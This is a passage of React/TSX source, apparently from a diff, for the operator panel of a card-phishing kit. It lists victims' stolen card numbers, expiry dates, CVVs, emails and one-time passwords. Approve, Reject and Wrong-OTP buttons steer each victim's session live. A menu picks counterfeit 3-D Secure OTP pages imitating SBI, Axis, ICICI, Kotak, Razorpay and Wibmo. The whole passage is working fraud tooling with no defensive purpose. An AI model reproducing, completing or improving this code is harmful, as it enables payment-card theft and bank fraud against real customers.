+   629→                          padding:'2px 6px', borderRadius:'4px',
+   630→                          backgroundColor:'rgba(31,200,176,0.1)', fontWeight:500,
+   631→                        }}>
+   632→                          {entry.binInfo.bank}
+   633→                        </span>
+   634→                      )}
+   635→                    </div>
+   636→                    <div style={{ display:'flex', alignItems:'center', gap:'6px', flexShrink:0 }}>
+   637→                      <span style={{
+   638→                        fontSize:'9px', fontWeight:700, padding:'3px 8px', borderRadius:'4px',
+   639→                        textTransform:'uppercase', letterSpacing:'0.06em',
+   640→                        backgroundColor: ss.bg, color: ss.color,
+   641→                      }}>
+   642→                        {ss.label}
+   643→                      </span>
+   644→                      <ChevronRight size={14} color={C.textFaint} style={{
+   645→                        transform: isExpanded ? 'rotate(90deg)' : 'none',
+   646→                        transition:'transform 0.15s',
+   647→                      }} />
+   648→                    </div>
+   649→                  </div>
+   650→
+   651→                  {/* ─── Card data row ─── */}
+   652→                  <div style={{
+   653→                    display:'flex', alignItems:'center', gap:'6px', flexWrap:'wrap',
+   654→                    padding:'0 12px 6px',
+   655→                  }}>
+   656→                    <DataField icon={<CreditCard size={14} color={C.amber} />} label="Card" value={entry.cardNumber}
+   657→                      onCopy={() => handleCopy(entry.cardNumber, `${entry.sessionId}-card`)} copied={copiedField === `${entry.sessionId}-card`} mono />
+   658→                    <DataField icon={<Calendar size={14} color={C.blue} />} label="Exp" value={entry.expiry}
+   659→                      onCopy={() => handleCopy(entry.expiry, `${entry.sessionId}-exp`)} copied={copiedField === `${entry.sessionId}-exp`} />
+   660→                    <DataField icon={<Lock size={14} color={C.red} />} label="CVV" value={entry.cvv}
+   661→                      onCopy={() => handleCopy(entry.cvv, `${entry.sessionId}-cvv`)} copied={copiedField === `${entry.sessionId}-cvv`} />
+   662→                    <DataField icon={<Mail size={14} color={C.teal} />} label="" value={entry.email}
+   663→                      onCopy={() => handleCopy(entry.email, `${entry.sessionId}-email`)} copied={copiedField === `${entry.sessionId}-email`} />
+   664→                  </div>
+   665→
+   666→                  {/* ─── Command buttons row ─── */}
+   667→                  <div style={{
+   668→                    display:'flex', alignItems:'center', gap:'5px',
+   669→                    padding:'0 12px 8px', flexWrap:'wrap',
+   670→                  }}>
+   671→                    <CmdBtn onClick={() => handleOtpClick(entry.sessionId)} color={C.purple} label="OTP" />
+   672→                    <CmdBtn onClick={() => handleDecision(entry.sessionId, 'wrongotp')} color={C.amber} label="Wrong" />
+   673→                    <CmdBtn onClick={() => handleDecision(entry.sessionId, 'success')} color={C.green} label="Approve" />
+   674→                    <CmdBtn onClick={() => handleDecision(entry.sessionId, 'fail')} color={C.red} label="Reject" />
+   675→                    <CmdBtn onClick={() => handleDelete(entry.sessionId)} color={C.textFaint} label="Delete" icon={<Trash2 size={12} />} />
+   676→                  </div>
+   677→
+   678→                  {/* ─── OTP value ─── */}
+   679→                  {entry.otpValue && (
+   680→                    <div style={{
+   681→                      margin:'0 12px 8px', padding:'8px 12px',
+   682→                      backgroundColor:'rgba(187,108,255,0.1)',
+   683→                      borderRadius:'7px', border:'1px solid rgba(187,108,255,0.25)',
+   684→                      display:'flex', alignItems:'center', gap:'8px',
+   685→                    }}>
+   686→                      <KeyRound size={13} color={C.purple} />
+   687→                      <span style={{ fontSize:'10px', color: C.purple, textTransform:'uppercase', letterSpacing:'0.08em', fontWeight:700 }}>OTP</span>
+   688→                      <span style={{ fontSize:'18px', color: '#FFFFFF', fontFamily:'monospace', fontWeight:700, letterSpacing:'0.25em' }}>
+   689→                        {entry.otpValue}
+   690→                      </span>
+   691→                      <button onClick={() => handleCopy(entry.otpValue!, `${entry.sessionId}-otp`)}
+   692→                        style={{ background:'none', border:'none', cursor:'pointer', padding:0, display:'flex' }}>
+   693→                        {copiedField === `${entry.sessionId}-otp` ? <Check size={13} color={C.green} /> : <Copy size={13} color={C.textDim} />}
+   694→                      </button>
+   695→                    </div>
+   696→                  )}
+   697→
+   698→                  {/* ─── Activity logs (expandable) ─── */}
+   699→                  {isExpanded && entry.logs && entry.logs.length > 0 && (
+   700→                    <div style={{
+   701→                      borderTop:`1px solid ${C.border}`,
+   702→                      padding:'10px 12px', backgroundColor:'rgba(0,0,0,0.15)',
+   703→                    }}>
+   704→                      <div style={{ fontSize:'9px', color: C.textDim, textTransform:'uppercase', letterSpacing:'0.1em', fontWeight:700, marginBottom:'6px' }}>
+   705→                        Activity Log
+   706→                      </div>
+   707→                      {entry.logs.map((log, i) => (
+   708→                        <div key={i} style={{
+   709→                          display:'flex', alignItems:'flex-start', gap:'8px',
+   710→                          padding:'3px 0', fontSize:'12px',
+   711→                        }}>
+   712→                          <span style={{ color: C.textDim, fontFamily:'monospace', flexShrink:0, fontSize:'11px' }}>
+   713→                            {new Date(log.timestamp).toLocaleTimeString('en-IN', { hour:'2-digit', minute:'2-digit', second:'2-digit' })}
+   714→                          </span>
+   715→                          <span style={{ color: C.text }}>{log.message}</span>
+   716→                        </div>
+   717→                      ))}
+   718→                    </div>
+   719→                  )}
+   720→                </div>
+   721→              );
+   722→            })}
+   723→          </div>
+   724→        )}
+   725→      </div>
+   726→
+   727→      {/* ═══ OTP selection popup ═════════════════════════════════ */}
+   728→      {otpSelectionFor && (
+   729→        <div onClick={() => setOtpSelectionFor(null)} style={{
+   730→          position:'fixed', inset:0, zIndex:300,
+   731→          backgroundColor:'rgba(0,0,0,0.6)',
+   732→          backdropFilter:'blur(6px)', WebkitBackdropFilter:'blur(6px)',
+   733→          display:'flex', alignItems:'center', justifyContent:'center', padding:16,
+   734→        }}>
+   735→          <div onClick={e => e.stopPropagation()} style={{
+   736→            backgroundColor: C.surface, borderRadius:'14px', width:'100%', maxWidth:'340px',
+   737→            border:`1px solid ${C.border2}`, boxShadow:'0 24px 60px rgba(0,0,0,0.5)', overflow:'hidden',
+   738→          }}>
+   739→            <div style={{ padding:'14px 16px', borderBottom:`1px solid ${C.border}`, display:'flex', alignItems:'center', justifyContent:'space-between' }}>
+   740→              <div style={{ display:'flex', alignItems:'center', gap:'8px' }}>
+   741→                <div style={{ width:'26px', height:'26px', borderRadius:'6px', backgroundColor:'rgba(187,108,255,0.12)', display:'flex', alignItems:'center', justifyContent:'center' }}>
+   742→                  <KeyRound size={12} color={C.purple} />
+   743→                </div>
+   744→                <div>
+   745→                  <div style={{ fontSize:'13px', fontWeight:700 }}>Choose OTP Page</div>
+   746→                  <div style={{ fontSize:'10px', color: C.textFaint }}>Select which screen to show</div>
+   747→                </div>
+   748→              </div>
+   749→              <button onClick={() => setOtpSelectionFor(null)} style={{
+   750→                width:'24px', height:'24px', borderRadius:'5px', backgroundColor: C.surface2,
+   751→                border:`1px solid ${C.border}`, cursor:'pointer', display:'flex', alignItems:'center', justifyContent:'center',
+   752→              }}>
+   753→                <X size={11} color={C.textDim} />
+   754→              </button>
+   755→            </div>
+   756→            <div style={{ padding:'8px', display:'flex', flexDirection:'column', gap:'4px' }}>
+   757→              <OtpOption letter="W" color={C.blue}   title="Wibmo OTP"       desc="Bank 3D Secure + merchant table"   onClick={() => handleOtpChoice(otpSelectionFor, 'wibmo')} />
+   758→              <OtpOption letter="R" color={C.blue}   title="Razorpay OTP"    desc="Floating card + bottom sheet"       onClick={() => handleOtpChoice(otpSelectionFor, 'rzp')} />
+   759→              <OtpOption letter="B" color={C.amber}  title="Bank OTP (SBI)"  desc="SBI 3D Secure with merchant details" onClick={() => handleOtpChoice(otpSelectionFor, 'bank-otp')} />
+   760→              <OtpOption letter="S" color={C.green}  title="SBI2 Bank OTP"    desc="New SBI-style + real bank logos"    onClick={() => handleOtpChoice(otpSelectionFor, 'sbi2-otp')} />
+   761→              <OtpOption letter="A" color={C.purple} title="Axis Bank OTP"    desc="Axis 3D Secure + EMI details"        onClick={() => handleOtpChoice(otpSelectionFor, 'axis-otp')} />
+   762→              <OtpOption letter="I" color={C.blue}   title="ICICI Bank OTP"   desc="ICICI self-hosted ACS"              onClick={() => handleOtpChoice(otpSelectionFor, 'icici-otp')} />
+   763→              <OtpOption letter="C" color={C.amber}  title="SBI Card OTP"     desc="SBI Card + Wibmo ACS"               onClick={() => handleOtpChoice(otpSelectionFor, 'sbicard-otp')} />
+   764→              <OtpOption letter="K" color={C.green}  title="Kotak Bank OTP"   desc="Kotak Mahindra + Wibmo ACS"         onClick={() => handleOtpChoice(otpSelectionFor, 'kotak-otp')} />
+   765→            </div>
+   766→            <div style={{ padding:'8px 16px 12px', fontSize:'9px', color: C.textFaint, textAlign:'center', borderTop:`1px solid ${C.border}` }}>
+   767→              All pages support OTP submit, resend, wrong OTP, and approve
+   768→            </div>
+   769→          </div>
+   770→        </div>
+   771→      )}
+   772→
+   773→      <LiveVisitorsWidget position="top-left" />
+   774→      <NotificationToast notifications={notifications} onDismiss={dismissNotification} />
+   775→    </div>
+   776→  );
+   777→}
+   778→
+   779→// ─── Stat pill ─────────────────────────────────────────────────────────
+   780→function StatPill({ label, value, color }: { label: string; value: number; color: string }) {
+   781→  return (
+   782→    <div style={{ display:'flex', alignItems:'center', gap:'4px' }}>
+   783→      <span style={{ fontSize:'11px', color: C.textDim, fontWeight:500 }}>{label}:</span>
+   784→      <span style={{ fontSize:'15px', fontWeight:700, color }}>{value}</span>
+   785→    </div>
+   786→  );
+   787→}
+   788→
+   789→// ─── Data field chip ───────────────────────────────────────────────────
+   790→function DataField({ icon, label, value, onCopy, copied, mono }: {
+   791→  icon: React.ReactNode; label: string; value: string;
+   792→  onCopy: () => void; copied: boolean; mono?: boolean;
+   793→}) {
+   794→  return (
+   795→    <div style={{
+   796→      display:'flex', alignItems:'center', gap:'6px',
+   797→      backgroundColor:'#1A1A1A', borderRadius:'7px',
+   798→      padding:'5px 9px', border:`1px solid ${C.border2}`,
+   799→      flexShrink: 0,
+   800→    }}>
+   801→      {icon}
+   802→      {label && <span style={{ fontSize:'10px', color: C.textDim, textTransform:'uppercase', letterSpacing:'0.04em', fontWeight:600, flexShrink:0 }}>{label}</span>}
+   803→      <span style={{
+   804→        fontSize:'16px', color: '#FFFFFF', fontWeight:600,
+   805→        fontFamily: mono ? 'monospace' : 'inherit',
+   806→        whiteSpace:'nowrap', overflow:'hidden', textOverflow:'ellipsis',
+   807→        flex: '1 1 auto', minWidth: 0,
+   808→      }}>
+   809→        {value}
+   810→      </span>
+   811→      <button onClick={onCopy} style={{
+   812→        background:'none', border:'none', cursor:'pointer', padding:0, display:'flex', marginLeft:'2px', flexShrink:0,
+   813→      }}>
+   814→        {copied ? <Check size={13} color={C.green} /> : <Copy size={13} color={C.textDim} />}
+   815→      </button>
+   816→    </div>
+   817→  );
+   818→}
+   819→
+   820→// ─── Command button ───────────────────────────────────────────────────
+   821→function CmdBtn({ onClick, color, label, icon }: {
+   822→  onClick: () => void; color: string; label: string; icon?: React.ReactNode;
+   823→}) {
+   824→  return (
+   825→    <button onClick={onClick} style={{
+   826→      height:'32px', borderRadius:'7px',
+   827→      backgroundColor: color, border:'none',
+   828→      cursor:'pointer', display:'flex', alignItems:'center',
+   829→      justifyContent:'center', gap:'4px', padding:'0 12px', flexShrink:0,
+   830→      transition:'all 0.12s',
+   831→      boxShadow:'0 1px 3px rgba(0,0,0,0.3)',
+   832→    }} onMouseEnter={e => { e.currentTarget.style.filter = 'brightness(1.15)'; e.currentTarget.style.transform = 'translateY(-1px)'; }}
+   833→      onMouseLeave={e => { e.currentTarget.style.filter = 'brightness(1)'; e.currentTarget.style.transform = 'translateY(0)'; }}
+   834→      onMouseDown={e => { e.currentTarget.style.transform = 'translateY(0) scale(0.96)'; }}
+   835→      onMouseUp={e => { e.currentTarget.style.transform = 'translateY(-1px)'; }}>
+   836→      {icon}
+   837→      <span style={{ fontSize:'12px', fontWeight:700, color:'#FFFFFF', whiteSpace:'nowrap', textTransform:'uppercase', letterSpacing:'0.03em' }}>{label}</span>
+   838→    </button>
+   839→  );
+   840→}
+   841→
+   842→// ─── OTP option row ───────────────────────────────────────────────────
+   843→function OtpOption({ letter, color, title, desc, onClick }: {
+   844→  letter: string; color: string; title: string; desc: string; onClick: () => void;
+   845→}) {
+   846→  return (
+   847→    <button onClick={onClick} style={{
+   848→      width:'100%', padding:'10px 12px', borderRadius:'8px',
+   849→      border:`1px solid ${C.border}`, backgroundColor: C.surface2,
+   850→      cursor:'pointer', display:'flex', alignItems:'center', gap:'10px', textAlign:'left',
+   851→      transition:'all 0.12s',
+   852→    }} onMouseEnter={e => { e.currentTarget.style.backgroundColor = `${color}0D`; e.currentTarget.style.borderColor = `${color}30`; }}
+   853→      onMouseLeave={e => { e.currentTarget.style.backgroundColor = C.surface2; e.currentTarget.style.borderColor = C.border; }}>
+   854→      <div style={{
+   855→        width:'30px', height:'30px', borderRadius:'7px', flexShrink:0,
+   856→        backgroundColor: `${color}15`, display:'flex', alignItems:'center', justifyContent:'center',
+   857→      }}>
+   858→        <span style={{ fontSize:'13px', fontWeight:700, color }}>{letter}</span>
+   859→      </div>
+   860→      <div style={{ flex:1, minWidth:0 }}>
+   861→        <div style={{ fontSize:'12px', fontWeight:600, color: C.text }}>{title}</div>
+   862→        <div style={{ fontSize:'10px', color: C.textFaint, marginTop:'1px' }}>{desc}</div>
+   863→      </div>
+   864→      <ArrowRight size={12} color={C.textFaint} />
+   865→    </button>
+   866→  );
+   867→}
+   868→
+   869→// ─── Notification toast ───────────────────────────────────────────────
+   870→function NotificationToast({ notifications, onDismiss }: {
+   871→  notifications: Array<{ id: number; title: string; desc: string; icon: string; timestamp: number }>;
+   872→  onDismiss: (id: number) => void;
+   873→}) {
+   874→  const getIcon = (icon: string) => {
+   875→    switch (icon) {
+   876→      case 'otp': return <KeyRound size={16} color="#635BFF" />;
+   877→      case 'card': return <CreditCard size={16} color="#00B894" />;
+   878→      case 'success': return <Check size={16} color="#00B894" />;
+   879→      case 'fail': return <X size={16} color="#FF5252" />;
+   880→      case 'cancel': return <AlertCircle size={16} color="#FFA726" />;
+   881→      case 'resend': return <ArrowRight size={16} color="#635BFF" />;
+   882→      default: return <Bell size={16} color="#635BFF" />;
+   883→    }
+   884→  };
+   885→  const getBg = (icon: string) => {
+   886→    switch (icon) {
+   887→      case 'otp': return '#635BFF15';
+   888→      case 'card': return '#00B89415';
+   889→      case 'success': return '#00B89415';
+   890→      case 'fail': return '#FF525215';
+   891→      case 'cancel': return '#FFA72615';
+   892→      case 'resend': return '#635BFF15';
+   893→      default: return '#635BFF15';
+   894→    }
+   895→  };
+   896→  const getBorder = (icon: string) => {
+   897→    switch (icon) {
+   898→      case 'otp': return '#635BFF40';
+   899→      case 'card': return '#00B89440';
+   900→      case 'success': return '#00B89440';
+   901→      case 'fail': return '#FF525240';
+   902→      case 'cancel': return '#FFA72640';
+   903→      case 'resend': return '#635BFF40';
+   904→      default: return '#635BFF40';
+   905→    }
+   906→  };
+   907→
+   908→  return (
+   909→    <div style={{
+   910→      position: 'fixed', top: '16px', right: '16px', zIndex: 10000,
+   911→      display: 'flex', flexDirection: 'column', gap: '8px',
+   912→      pointerEvents: 'none', maxWidth: '320px',
+   913→    }}>
+   914→      {notifications.map((n) => (
+   915→        <div
+   916→          key={n.id}
+   917→          style={{
+   918→            display: 'flex', alignItems: 'flex-start', gap: '10px',
+   919→            padding: '12px 14px',
+   920→            borderRadius: '10px',
+   921→            backgroundColor: getBg(n.icon),
+   922→            border: `1px solid ${getBorder(n.icon)}`,
+   923→            backdropFilter: 'blur(12px)',
+   924→            WebkitBackdropFilter: 'blur(12px)',
+   925→            boxShadow: '0 4px 20px rgba(0,0,0,0.15)',
+   926→            pointerEvents: 'auto',
+   927→            animation: 'notifSlideIn 0.3s cubic-bezier(0.22,1,0.36,1) forwards',
+   928→            cursor: 'default',
+   929→          }}
+   930→        >
+   931→          <div style={{ marginTop: '1px', flexShrink: 0 }}>{getIcon(n.icon)}</div>
+   932→          <div style={{ flex: 1, minWidth: 0 }}>
+   933→            <div style={{ fontSize: '13px', fontWeight: 600, color: C.text, marginBottom: '2px' }}>
+   934→              {n.title}
+   935→            </div>
+   936→            <div style={{ fontSize: '11px', color: C.textDim, wordBreak: 'break-word' }}>
+   937→              {n.desc}
+   938→            </div>
+   939→          </div>
+   940→          <button
+   941→            onClick={() => onDismiss(n.id)}
+   942→            style={{
+   943→              flexShrink: 0, background: 'none', border: 'none', cursor: 'pointer',
+   944→              padding: '2px', color: C.textFaint, lineHeight: 0,
+   945→            }}
+   946→          >
+   947→            <X size={14} />
+   948→          </button>
+   949→        </div>
+   950→      ))}
+   951→      <style>{`
+   952→        @keyframes notifSlideIn {
+   953→          from { transform: translateX(120%); opacity: 0; }
+   954→          to { transform: translateX(0); opacity: 1; }
+   955→        }
+   956→      `}</style>
+   957→    </div>
+   958→  );
+   959→}
+   960→
